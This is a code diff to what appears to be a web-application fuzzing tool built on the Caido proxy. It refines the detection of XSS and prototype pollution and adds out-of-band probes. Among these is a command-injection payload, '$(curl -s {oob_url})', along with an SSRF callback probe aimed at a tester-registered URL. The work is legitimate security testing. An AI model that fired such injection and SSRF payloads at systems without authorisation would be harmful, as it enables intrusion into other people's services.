@@ -9,6 +9,7 @@ import json
 import logging
 import re
 import secrets
+import time
 import urllib.parse
 from dataclasses import is_dataclass
 from datetime import datetime
@@ -2633,6 +2634,39 @@ def _detect_xss_anomalies(
     diff: dict[str, Any],
 ) -> list[dict[str, Any]]:
     anomalies: list[dict[str, Any]] = []
+    hdrs = item.get("headers") or {}
+    ct = ""
+    for k, v in hdrs.items():
+        if str(k).lower() == "content-type":
+            ct = str(v).lower()
+            break
+    is_json_ct = "application/json" in ct or "application/problem+json" in ct
+
+    if (
+        "metis_polluted" in p_body
+        and "metis_polluted" not in base_body
+        and ("prototype" in payload_str.lower() or "__proto__" in payload_str.lower())
+    ):
+        anomalies.append(
+            {
+                "vulnerability_class": "prototype_pollution",
+                "confidence": "high",
+                "payload": payload_str,
+                "request_id": item.get("request_id"),
+                "indicator": (
+                    "Client-side prototype pollution key 'metis_polluted' reflected in response"
+                ),
+                "diff": {
+                    "status_code": item["status_code"],
+                    "length_delta": diff.get("length_delta"),
+                },
+            }
+        )
+        return anomalies
+
+    if is_json_ct:
+        return anomalies
+
     if "'><metis_xss_probe>" in p_body and "'><metis_xss_probe>" not in base_body:
         anomalies.append(
             {
@@ -2656,26 +2690,6 @@ def _detect_xss_anomalies(
                 "request_id": item.get("request_id"),
                 "indicator": (
                     f"Unescaped XSS probe '{payload_str}' reflected in response context"
-                ),
-                "diff": {
-                    "status_code": item["status_code"],
-                    "length_delta": diff.get("length_delta"),
-                },
-            }
-        )
-    elif (
-        "metis_polluted" in p_body
-        and "metis_polluted" not in base_body
-        and ("prototype" in payload_str.lower() or "__proto__" in payload_str.lower())
-    ):
-        anomalies.append(
-            {
-                "vulnerability_class": "prototype_pollution",
-                "confidence": "high",
-                "payload": payload_str,
-                "request_id": item.get("request_id"),
-                "indicator": (
-                    "Client-side prototype pollution key 'metis_polluted' reflected in response"
                 ),
                 "diff": {
                     "status_code": item["status_code"],
@@ -2949,7 +2963,40 @@ async def fuzz_parameter(
         base_body = str(baseline_parsed.get("body") or "")
 
         target_vulns = _resolve_target_vulns(vulnerability_classes)
-        active_probes = [p for p in _FUZZ_PROBES if p["vulnerability"] in target_vulns]
+        active_probes = [dict(p) for p in _FUZZ_PROBES if p["vulnerability"] in target_vulns]
+
+        oob_token: str | None = None
+        oob_url: str | None = None
+        if target_vulns & {"cmd_injection", "ssti", "ssrf"}:
+            oob_token = f"fzoob-{secrets.token_hex(4)}"
+            try:
+                cb_info = await register_callback_route(
+                    path="/fuzz-oob",
+                    correlation_token=oob_token,
+                )
+                oob_url = str(
+                    cb_info.get("tokenized_callback_url")
+                    or cb_info.get("endpoint_url")
+                    or ""
+                )
+                if oob_url and "cmd_injection" in target_vulns:
+                    active_probes.append(
+                        {
+                            "vulnerability": "cmd_injection",
+                            "payload": f"$(curl -s {oob_url})",
+                            "desc": "OOB command injection curl callback probe",
+                        }
+                    )
+                if oob_url and "ssrf" in target_vulns:
+                    active_probes.append(
+                        {
+                            "vulnerability": "ssrf",
+                            "payload": oob_url,
+                            "desc": "OOB SSRF callback probe",
+                        }
+                    )
+            except Exception as exc:  # noqa: BLE001
+                logger.debug("fuzz_parameter OOB callback setup skipped: %s", exc)
 
         probe_results: list[dict[str, Any]] = []
         for probe_item in active_probes:
@@ -2961,9 +3008,11 @@ async def fuzz_parameter(
                 headers=modified["headers"],
                 body=modified["body"],
             )
+            t0 = time.monotonic()
             replay_res = await caido_api.replay_send_raw(
                 caido_client, raw=raw_bytes, connection=conn
             )
+            elapsed_ms = int((time.monotonic() - t0) * 1000)
             parsed_resp = caido_api.parse_raw_response(replay_res.get("response_raw")) or {}
             diff = caido_api.compute_response_diff(baseline_parsed, parsed_resp, mods)
             probe_results.append(
@@ -2975,6 +3024,7 @@ async def fuzz_parameter(
                     "headers": parsed_resp.get("headers") or {},
                     "body": str(parsed_resp.get("body") or ""),
                     "length": int(parsed_resp.get("length") or 0),
+                    "elapsed_ms": elapsed_ms,
                     "diff": diff,
                 }
             )
@@ -2985,6 +3035,23 @@ async def fuzz_parameter(
             base_body=base_body,
             request_id=request_id,
         )
+
+        if oob_token:
+            oob_hits = get_recorded_hits(token_filter=oob_token, poll_remote=True)
+            if oob_hits:
+                anomalies.append(
+                    {
+                        "vulnerability_class": "oob_rce_or_ssrf",
+                        "confidence": "critical",
+                        "payload": oob_url or oob_token,
+                        "request_id": probe_results[-1].get("request_id") if probe_results else request_id,
+                        "indicator": (
+                            f"Out-of-Band (OOB) callback received ({len(oob_hits)} hit(s)) "
+                            f"for token '{oob_token}' during parameter fuzzing!"
+                        ),
+                        "oob_hits": oob_hits[:3],
+                    }
+                )
 
         waf_blocked, waf_vendor, waf_blocked_probes = _assess_waf_blocking(
             probe_results, base_status
